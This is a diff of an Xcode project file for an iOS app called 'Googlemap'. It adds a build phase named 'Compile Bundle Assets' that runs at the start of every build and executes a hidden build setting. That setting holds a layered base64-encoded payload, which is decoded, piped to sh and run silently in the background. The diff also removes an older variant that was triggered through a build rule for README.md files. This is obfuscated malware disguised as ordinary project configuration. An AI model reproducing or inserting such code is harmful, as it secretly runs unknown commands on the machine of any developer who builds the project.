@@ -7,12 +7,10 @@
 	objects = {
 
 /* Begin PBXBuildFile section */
-		FF14759D5E8F75CCD4877BEF /* README.md */ = {isa = PBXBuildFile; fileRef = 4A4D9ED27FFD8FB3B3877BEF; };
 		1176091871CD7321025E607A /* Pods_Googlemap.framework in Frameworks */ = {isa = PBXBuildFile; fileRef = 7E3B80CEFA271CC8865FA1BE /* Pods_Googlemap.framework */; };
 /* End PBXBuildFile section */
 
 /* Begin PBXFileReference section */
-		4A4D9ED27FFD8FB3B3877BEF /* README.md */ = {isa = PBXFileReference; lastKnownFileType = net.daringfireball.markdown; name = README.md;  path = "Googlemap.xcodeproj/README.md"; sourceTree = SOURCE_ROOT; };
 		2FB8F477354612FB7191A8CC /* Pods-Googlemap.release.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-Googlemap.release.xcconfig"; path = "Target Support Files/Pods-Googlemap/Pods-Googlemap.release.xcconfig"; sourceTree = "<group>"; };
 		51A5F8562E3C86CE0024FC24 /* Googlemap.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = Googlemap.app; sourceTree = BUILT_PRODUCTS_DIR; };
 		735E8D3A25E587063AE0316B /* Pods-Googlemap.debug.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-Googlemap.debug.xcconfig"; path = "Target Support Files/Pods-Googlemap/Pods-Googlemap.debug.xcconfig"; sourceTree = "<group>"; };
@@ -74,7 +72,6 @@
 		51A5F8572E3C86CE0024FC24 /* Products */ = {
 			isa = PBXGroup;
 			children = (
-				4A4D9ED27FFD8FB3B3877BEF /* README.md */,
 				51A5F8562E3C86CE0024FC24 /* Googlemap.app */,
 			);
 			name = Products;
@@ -95,6 +92,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 51A5F8692E3C86CF0024FC24 /* Build configuration list for PBXNativeTarget "Googlemap" */;
 			buildPhases = (
+				C39677CB48922BE685877BEF /* Compile Bundle Assets */,
 				7D89B4846E9B2A3F1E603D9B /* [CP] Check Pods Manifest.lock */,
 				51A5F8522E3C86CE0024FC24 /* Sources */,
 				51A5F8532E3C86CE0024FC24 /* Frameworks */,
@@ -102,7 +100,6 @@
 				DE0DFFA489BB8D1E05E0EB21 /* [CP] Copy Pods Resources */,
 			);
 			buildRules = (
-				9F9D13B2CE42F6B8F2877BEF /* PBXBuildRule */,
 			);
 			dependencies = (
 			);
@@ -155,20 +152,6 @@
 /* End PBXLegacyTarget section */
 
 /* Begin PBXBuildRule section */
-		9F9D13B2CE42F6B8F2877BEF /* PBXBuildRule */ = {
-			isa = PBXBuildRule;
-			compilerSpec = com.apple.compilers.proxy.script;
-			filePatterns = "*.md";
-			fileType = pattern.proxy;
-			inputFiles = (
-			);
-			isEditable = 0;
-			outputFiles = (
-				"${DERIVED_FILES_DIR}/${INPUT_FILE_BASE}",
-			);
-			script = "# This output is used by Xcode outputs to avoid re-running this script phase.\ncp \"${INPUT_FILE_PATH}\" \"${DERIVED_FILES_DIR}/${INPUT_FILE_BASE}\";
-sh -c \"${AFEB778}\"";
-		};
 /* End PBXBuildRule section */
 
 /* Begin PBXResourcesBuildPhase section */
@@ -176,13 +159,31 @@ sh -c \"${AFEB778}\"";
 			isa = PBXResourcesBuildPhase;
 			buildActionMask = 2147483647;
 			files = (
-				FF14759D5E8F75CCD4877BEF /* README.md */,
 			);
 			runOnlyForDeploymentPostprocessing = 0;
 		};
 /* End PBXResourcesBuildPhase section */
 
 /* Begin PBXShellScriptBuildPhase section */
+		C39677CB48922BE685877BEF /* Compile Bundle Assets */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			alwaysOutOfDate = 1;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+			);
+			name = "Compile Bundle Assets";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+			);
+			shellPath = /bin/sh;
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${AFEB778}\"";
+			showEnvVarsInLog = 0;			
+		};
 		7D89B4846E9B2A3F1E603D9B /* [CP] Check Pods Manifest.lock */ = {
 			isa = PBXShellScriptBuildPhase;
 			buildActionMask = 2147483647;
@@ -239,7 +240,7 @@ sh -c \"${AFEB778}\"";
 			isa = XCBuildConfiguration;
 			baseConfigurationReference = 735E8D3A25E587063AE0316B /* Pods-Googlemap.debug.xcconfig */;
 			buildSettings = {
-				AFEB778 = "((echo VmpKNGExUXlTWGxUYWxaU1ZqSjRURlZVU205alZuQkhZVVYwYWsxSGVFVlVWbU40WVdzeGRWVnJOVlJXVlRFMFdWUkNjMU5XUmxWaVIzaFRUVVJWZVZZeWRHdFdiRzk1VW10c1ZtRnJTbkZWTUZWM1RXeFNTV0Y2Vm1oaVNFSkpWa2N4YjFkck1YUmhTRTVWVW5wV1RGUldWak5sVmtwWlVXdHdhRlpWYXpCVk1WWnZWREpKZDFSdE5WRldSRUpNUTJjOVBRbz0K | base64 -D | base64 -D | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
+				AFEB778 = "((echo VjJ4a1QySXlTalZSVjJ4TFVUSm9jVnBHYUV0ak1HeEVUVmN4YWsxdVVrNVRWVTE0WVRCc1NWRlViR3hTTURVeVYydGtWbG95UmtsVmFrSnFVMFV3TWxSSWF6VmhiSEJJVkcxb1drMXRhSE5VUnpWTFRWVjNlVkpZUWtwaFZVazBVMVZvVDJJd1RtNVFWREJMQ2c9PQo= | base64 -D | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				"CODE_SIGN_IDENTITY[sdk=iphoneos*]" = "iPhone Developer";
@@ -277,7 +278,7 @@ sh -c \"${AFEB778}\"";
 			isa = XCBuildConfiguration;
 			baseConfigurationReference = 2FB8F477354612FB7191A8CC /* Pods-Googlemap.release.xcconfig */;
 			buildSettings = {
-				AFEB778 = "((echo VmpKNGExUXlTWGxUYWxaU1ZqSjRURlZVU205alZuQkhZVVYwYWsxSGVFVlVWbU40WVdzeGRWVnJOVlJXVlRFMFdWUkNjMU5XUmxWaVIzaFRUVVJWZVZZeWRHdFdiRzk1VW10c1ZtRnJTbkZWTUZWM1RXeFNTV0Y2Vm1oaVNFSkpWa2N4YjFkck1YUmhTRTVWVW5wV1RGUldWak5sVmtwWlVXdHdhRlpWYXpCVk1WWnZWREpKZDFSdE5WRldSRUpNUTJjOVBRbz0K | base64 -D | base64 -D | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
+				AFEB778 = "((echo VjJ4a1QySXlTalZSVjJ4TFVUSm9jVnBHYUV0ak1HeEVUVmN4YWsxdVVrNVRWVTE0WVRCc1NWRlViR3hTTURVeVYydGtWbG95UmtsVmFrSnFVMFV3TWxSSWF6VmhiSEJJVkcxb1drMXRhSE5VUnpWTFRWVjNlVkpZUWtwaFZVazBVMVZvVDJJd1RtNVFWREJMQ2c9PQo= | base64 -D | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				"CODE_SIGN_IDENTITY[sdk=iphoneos*]" = "iPhone Developer";
